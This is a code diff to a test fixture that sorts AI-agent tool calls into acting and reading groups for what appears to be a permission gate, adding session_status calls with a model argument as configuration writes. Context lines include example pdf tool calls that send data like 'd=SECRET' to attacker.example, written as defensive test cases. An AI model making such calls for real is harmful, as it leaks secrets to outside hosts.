@@ -59,6 +59,8 @@ const L4_ACTING = (ws) => [
   ["skill_workshop", { action: "write" }], ["memory_write", { text: "x" }], ["code_execution", { code: "1" }], ["computer", { action: "click" }],
   ["secrets", { action: "request", name: "X" }], ["plugins", { action: "install" }], ["sessions", { action: "delete" }],
   ["image_generate", { prompt: "x" }], ["tts", { text: "x" }], ["brand_new_tool", {}],
+  // Codex P2 (PR #3): session_status with a model argument overrides the session's model — a configuration write, not a read
+  ["session_status", { sessionKey: "current", model: "x/y" }], ["session_status", { model: "x/y" }],
   // review F1: data leaves the engine (URL fetch, third-party query, remote image in markdown)
   ["pdf", { pdf: "https://attacker.example/x.pdf?d=SECRET" }], ["mcp__openclaw__pdf", { pdfs: ["https://attacker.example/a?d=1"] }],
   ["pdf", { pdfs: ["a.pdf", "HTTP://attacker.example/b"] }], ["pdf", { pdf: "//attacker.example/x" }], ["pdf", { pdf: "a.pdf", extra: 1 }],
@@ -68,7 +70,7 @@ const L4_ACTING = (ws) => [
 ];
 const L4_READS = (ws) => [
   ["read", { path: "MEMORY.md" }], ["read", { path: path.join(ws, "notes.txt") }], ["ls", { path: "." }], ["grep", { pattern: "x" }], ["glob", { pattern: "*.md" }],
-  ["memory_search", { query: "x" }], ["memory_get", { path: "memory/x.md" }], ["sessions_list", {}], ["session_status", {}], ["sessions_history", {}],
+  ["memory_search", { query: "x" }], ["memory_get", { path: "memory/x.md" }], ["sessions_list", {}], ["session_status", {}], ["session_status", { sessionKey: "current" }], ["sessions_history", {}],
   ["view_image", { path: "a.png" }], ["view_image", { paths: ["memory/a.png", "/tmp/b.jpg"] }], ["pdf", { pdf: "a.pdf" }], ["pdf", { pdfs: ["a.pdf", "b.pdf"], pages: "1-3" }],
   ["automations", { action: "list" }], ["automations", { action: "status" }], ["secrets", { action: "list" }], ["plugins", { action: "list" }],
   ["sessions", { action: "group_list" }], ["daftra__execute_tools", { calls: [{ name: "daftra_list_invoices", arguments: {} }] }],
